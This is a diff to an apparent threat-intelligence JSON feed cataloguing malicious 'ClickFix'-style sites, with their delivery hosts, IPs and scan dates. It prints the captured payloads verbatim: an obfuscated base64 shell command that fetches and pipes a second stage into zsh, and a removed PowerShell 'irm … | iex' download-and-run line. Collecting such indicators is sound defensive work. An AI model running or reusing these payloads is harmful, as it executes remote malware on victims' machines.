@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "mediaanimal.tv",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "203.98.95.2"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29946122",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_db94=fd3959f24c07;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC82ODZiYzlhMWRjMWNhZDllZDJkNDhkODY1ZTgwM2U5YWFiNWJhYTEwMTZjZmMwMmIyMWE2OGVlOThiMjI1NmZkJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxf90b10013j0omlno603ha6",
+    "ScannedAt": "2026-12-08T22:05:50.476000+00:00"
+  },
+  {
     "UrlDomain": "eleglance.org",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -9775,24 +9795,5 @@
     ],
     "ReportId": "cmx2ildup0jfe0omlyunrstiu",
     "ScannedAt": "2026-11-30T00:13:10.155000+00:00"
-  },
-  {
-    "UrlDomain": "www.shahajada-al-mursalin.rf.gd",
-    "DeliveryUrl": [
-      "cosmical2049.com"
-    ],
-    "PayloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "IP": [
-      "185.27.134.144"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
-    "ResolvedDownloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "ReportId": "cmx2eozr80fsg0oml23nt8ndg",
-    "ScannedAt": "2026-11-29T22:24:00.070000+00:00"
   }
 ]
